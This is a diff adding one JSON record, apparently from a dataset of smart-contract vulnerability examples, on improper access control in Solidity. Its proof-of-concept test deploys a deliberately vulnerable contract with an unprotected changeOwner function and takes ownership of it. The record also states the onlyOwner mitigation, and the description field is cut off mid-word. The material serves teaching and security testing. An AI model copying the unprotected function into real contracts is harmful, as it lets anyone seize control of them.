@@ -1,0 +1,22 @@
+{
+  "id": "defivuln_visibility",
+  "slug": "visibility_visibility",
+  "vuln_type": "Visibility",
+  "protocol_name": "Visibility",
+  "attack_date": "2026-04-13",
+  "tags": [
+    "DeFiVulnLabs",
+    "defivulnlabs",
+    "vulnerability-example",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "The default visibility of the function is Public. If there is an unsafe visibility setting, the attacker can directly call the sensitive function in the smart contract. The ownerGame contract has a changeOwner function that is intended to change the owner of the contract. However, due to improper access control, this function is publicly accessible and can be called by any external account or contract. As a result, an attacker can call this function to change the ownership of the contract and ta",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.18;\nimport \"forge-std/Test.sol\";\n\n/*\nName: Improper Access Control Vulnerability\n\nDescription:\nThe default visibility of the function is Public. \nIf there is an unsafe visibility setting, the attacker can directly call the sensitive function in the smart contract.\n\nThe ownerGame contract has a changeOwner function that is intended to change the owner of the contract.\nHowever, due to improper access control, this function is publicly accessible and \ncan be called by any external account or contract. As a result, an attacker can call this function\nto change the ownership of the contract and take control.\n\nImpact: the owner of the contract can be changed by anyone.\n\nMitigation:\nUse access control modifiers: Solidity provides modifiers, such as onlyOwner, \nwhich can be used to restrict the access of functions\n \n*/\n\ncontract ContractTest is Test {\n    ownerGame ownerGameContract;\n\n    function testVisibility() public {\n        ownerGameContract = new ownerGame();\n        console.log(\n            \"Before exploiting, owner of ownerGame:\",\n            ownerGameContract.owner()\n        );\n        ownerGameContract.changeOwner(msg.sender);\n        console.log(\n            \"After exploiting, owner of ownerGame:\",\n            ownerGameContract.owner()\n        );\n        console.log(\"Exploit completed\");\n    }\n\n    receive() external payable {}\n}\n\ncontract ownerGame {\n    address public owner;\n\n    constructor() {\n        owner = msg.sender;\n    }\n\n    // wrong visibility of changeOwner function should be onlyOwner\n    function changeOwner(address _new) public {\n        owner = _new;\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiVulnLabs",
+    "sol_path": "src/test/Visibility.sol",
+    "mitigation": "Use access control modifiers: Solidity provides modifiers, such as onlyOwner, which can be used to restrict the access of functions"
+  }
+}
